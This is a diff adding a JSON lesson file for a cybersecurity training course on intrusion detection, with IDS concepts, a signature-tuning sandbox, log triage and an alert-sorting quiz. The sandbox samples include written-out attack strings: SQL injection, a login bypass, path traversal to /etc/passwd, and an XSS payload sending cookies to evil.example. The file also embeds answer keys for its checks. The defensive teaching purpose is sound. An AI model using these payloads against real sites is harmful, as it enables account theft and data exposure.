@@ -1,0 +1,407 @@
+{
+  "_comment": "Lesson content for CyberGuard's Training Academy. Edit text here and restart the server. 'check' holds the secret answer and is never sent to the browser.",
+  "slug": "intrusion-detection",
+  "title": "Intrusion Detection Basics",
+  "difficulty": "intermediate",
+  "est_minutes": 16,
+  "summary": "Tune an IDS to catch every attack without false alarms, then triage real alerts like a SOC analyst.",
+  "objectives": [
+    "Explain IDS vs IPS, signature vs anomaly, network vs host",
+    "Understand true and false positives and negatives",
+    "Tune signatures to balance detection and noise",
+    "Find the most important alerts in an IDS log"
+  ],
+  "steps": [
+    {
+      "key": "story",
+      "stage": "story",
+      "title": "Thousands of alerts, three that mattered",
+      "blocks": [
+        {
+          "type": "text",
+          "text": "ShopKart's intrusion detection system raised alerts every day for months. Most were noise, so people stopped reading them. Among them, quietly: a SQL injection, a reverse shell and a 46 MB upload to an unknown host."
+        },
+        {
+          "type": "text",
+          "text": "An IDS is only useful if its alerts are accurate and someone acts on them."
+        }
+      ]
+    },
+    {
+      "key": "how",
+      "stage": "how",
+      "title": "How intrusion detection works",
+      "blocks": [
+        {
+          "type": "table",
+          "columns": [
+            "Term",
+            "Meaning"
+          ],
+          "rows": [
+            [
+              "IDS",
+              "Intrusion Detection System: watches and raises alerts"
+            ],
+            [
+              "IPS",
+              "Intrusion Prevention System: can also block, in real time"
+            ],
+            [
+              "NIDS",
+              "Watches network traffic (Suricata, Snort, Zeek)"
+            ],
+            [
+              "HIDS",
+              "Watches one computer's files, logs and processes (Wazuh, OSSEC)"
+            ],
+            [
+              "Signature",
+              "Matches known attack patterns, e.g. 'UNION SELECT'"
+            ],
+            [
+              "Anomaly",
+              "Learns normal behaviour and flags what differs"
+            ]
+          ],
+          "caption": ""
+        },
+        {
+          "type": "table",
+          "columns": [
+            "",
+            "Alert raised",
+            "No alert"
+          ],
+          "rows": [
+            [
+              "Real attack",
+              "True positive (good)",
+              "False negative (missed!)"
+            ],
+            [
+              "Normal traffic",
+              "False positive (noise)",
+              "True negative (good)"
+            ]
+          ],
+          "caption": "Too many false positives and analysts start ignoring alerts (alert fatigue)."
+        }
+      ]
+    },
+    {
+      "key": "watch",
+      "stage": "watch",
+      "title": "Replay: from packet to alert",
+      "check": {
+        "type": "replay_watched"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Follow the SQL injection request through the IDS."
+        }
+      ],
+      "panel": {
+        "type": "replay",
+        "title": "Signature match",
+        "frames": [
+          {
+            "caption": "A request arrives at shop.lab. A copy passes through the IDS sensor.",
+            "attacker": "185.220.101.47",
+            "request": "GET /search?q=laptop%27%20UNION%20SELECT...",
+            "server": "",
+            "data": "",
+            "focus": "request",
+            "alert": false
+          },
+          {
+            "caption": "The IDS decodes it (%27 becomes ', %20 becomes a space) so attackers cannot hide behind encoding.",
+            "attacker": "",
+            "request": "...laptop' UNION SELECT username,password...",
+            "server": "",
+            "data": "",
+            "focus": "request",
+            "alert": false
+          },
+          {
+            "caption": "It checks thousands of signatures. One matches: 'Possible SQL Injection Attempt UNION SELECT'.",
+            "attacker": "",
+            "request": "",
+            "server": "Signature 2006446 matched",
+            "data": "",
+            "focus": "server",
+            "alert": true
+          },
+          {
+            "caption": "An alert with priority 1 is written to fast.log and sent to the SIEM. An IPS could also drop the request.",
+            "attacker": "",
+            "request": "",
+            "server": "",
+            "data": "[Priority: 1] alert for analysts",
+            "focus": "data",
+            "alert": true
+          },
+          {
+            "caption": "The alert is only useful if an analyst reads it. That is triage, and it is the Detect stage.",
+            "attacker": "",
+            "request": "",
+            "server": "",
+            "data": "Next: triage",
+            "focus": "data",
+            "alert": false,
+            "reset": true
+          }
+        ],
+        "labels": {
+          "attacker": "Source",
+          "request": "Traffic",
+          "server": "IDS engine",
+          "data": "Output"
+        }
+      }
+    },
+    {
+      "key": "try",
+      "stage": "try",
+      "title": "Tune the IDS",
+      "xp": 75,
+      "coins": 15,
+      "check": {
+        "type": "sandbox_result",
+        "goal": "tuned"
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Choose which patterns raise an alert, then run ten recorded requests through the IDS. Six are attacks and four are normal visitors."
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Goal",
+          "text": "Catch all six attacks with zero false alarms. A pattern that is too broad also matches normal traffic; read the normal requests carefully."
+        }
+      ],
+      "panel": {
+        "type": "sandbox",
+        "sandbox": "ids_tuner",
+        "mode": "vulnerable",
+        "title": "Suricata signature tuning",
+        "signatures": [
+          {
+            "id": "select",
+            "label": "Word SELECT anywhere"
+          },
+          {
+            "id": "union",
+            "label": "UNION SELECT"
+          },
+          {
+            "id": "or11",
+            "label": "' OR 1=1"
+          },
+          {
+            "id": "quote",
+            "label": "Any single quote '"
+          },
+          {
+            "id": "script",
+            "label": "<script"
+          },
+          {
+            "id": "onerror",
+            "label": "onerror= (HTML event handler)"
+          },
+          {
+            "id": "admin",
+            "label": "Word admin in the address"
+          },
+          {
+            "id": "sqlmap",
+            "label": "User-Agent: sqlmap"
+          },
+          {
+            "id": "traversal",
+            "label": "../ (folder traversal)"
+          }
+        ],
+        "samples": [
+          {
+            "id": "s1",
+            "text": "GET /search?q=laptop' UNION SELECT username,password FROM users-- -"
+          },
+          {
+            "id": "s2",
+            "text": "POST /login  user=admin' OR 1=1-- &pass=x"
+          },
+          {
+            "id": "s3",
+            "text": "POST /comments  body=<script>fetch('//evil.example/c?'+document.cookie)</script>"
+          },
+          {
+            "id": "s4",
+            "text": "POST /comments  body=<img src=x onerror=alert(document.domain)>"
+          },
+          {
+            "id": "s5",
+            "text": "GET /products?id=1042 AND 1=1   User-Agent: sqlmap/1.8.11"
+          },
+          {
+            "id": "s6",
+            "text": "GET /download?file=../../../../etc/passwd"
+          },
+          {
+            "id": "s7",
+            "text": "GET /search?q=best selection of laptops"
+          },
+          {
+            "id": "s8",
+            "text": "GET /reviews?author=Siobhan O'Brien"
+          },
+          {
+            "id": "s9",
+            "text": "GET /admin/login   (the shop's own admin, from 10.10.20.5)"
+          },
+          {
+            "id": "s10",
+            "text": "GET /products/2210   User-Agent: Mozilla/5.0"
+          }
+        ]
+      }
+    },
+    {
+      "key": "detect",
+      "stage": "detect",
+      "title": "Triage the alert log",
+      "xp": 40,
+      "coins": 10,
+      "check": {
+        "type": "command_output",
+        "reads": [
+          "/var/log/suricata/fast.log"
+        ],
+        "commands": [
+          "grep"
+        ],
+        "output_contains": [
+          "Priority: 1",
+          "10.10.20.66:4444"
+        ],
+        "max_lines": 10,
+        "success_text": "Three priority-1 alerts: the SQL injection on shop.lab, a reverse shell from this workstation to 10.10.20.66:4444, and the 46 MB upload to 10.10.20.66:8080. Those three are where an analyst starts."
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Suricata writes its alerts to **/var/log/suricata/fast.log**. Each has a **priority**: 1 is the most serious. Start with those."
+        },
+        {
+          "type": "code",
+          "lang": "bash",
+          "title": "1. How many alerts?",
+          "code": "wc -l fast.log",
+          "highlight": []
+        },
+        {
+          "type": "code",
+          "lang": "bash",
+          "title": "2. Which kinds?",
+          "code": "grep -o \"Priority: [0-9]\" fast.log | sort | uniq -c",
+          "highlight": []
+        },
+        {
+          "type": "code",
+          "lang": "bash",
+          "title": "3. Only the most serious",
+          "code": "grep \"Priority: 1\" fast.log",
+          "highlight": []
+        }
+      ],
+      "panel": {
+        "type": "terminal",
+        "machine": "analyst-ws",
+        "cwd": "/var/log/suricata",
+        "title": "CyberGuard OS: analyst-ws",
+        "task": "Show only the priority 1 alerts in fast.log.",
+        "hints": [
+          "Each alert line contains [Priority: N].",
+          "grep prints only the lines that match.",
+          "Full command:  grep \"Priority: 1\" fast.log"
+        ]
+      }
+    },
+    {
+      "key": "defend",
+      "stage": "defend",
+      "title": "Real alert or false alarm?",
+      "xp": 25,
+      "coins": 5,
+      "check": {
+        "type": "sort",
+        "answer": {
+          "a": "real",
+          "b": "noise",
+          "c": "real",
+          "d": "noise",
+          "e": "real",
+          "f": "noise"
+        }
+      },
+      "blocks": [
+        {
+          "type": "text",
+          "text": "Triage these alerts from the case. Which need action, and which are false positives to tune away?"
+        },
+        {
+          "type": "callout",
+          "tone": "tip",
+          "title": "Triage questions",
+          "text": "Does it match a known attack? Did it succeed? Is the source expected to do this?"
+        }
+      ],
+      "panel": {
+        "type": "sort",
+        "prompt": "Investigate now, or tune it out?",
+        "buckets": [
+          {
+            "id": "real",
+            "label": "Real: investigate",
+            "icon": "siren"
+          },
+          {
+            "id": "noise",
+            "label": "False positive: tune",
+            "icon": "volume-x"
+          }
+        ],
+        "items": [
+          {
+            "id": "a",
+            "text": "Reverse shell from 10.10.20.5 to 10.10.20.66:4444"
+          },
+          {
+            "id": "b",
+            "text": "'curl User-Agent outbound' from the analyst running curl on purpose"
+          },
+          {
+            "id": "c",
+            "text": "UNION SELECT in a search request from 185.220.101.47"
+          },
+          {
+            "id": "d",
+            "text": "'APT User-Agent outbound' from shop.lab installing updates"
+          },
+          {
+            "id": "e",
+            "text": "46 MB upload from a workstation to 10.10.20.66:8080"
+          },
+          {
+            "id": "f",
+            "text": "'Possible SQL keyword' on a search for 'best selection of laptops'"
+          }
+        ]
+      }
+    }
+  ]
+}
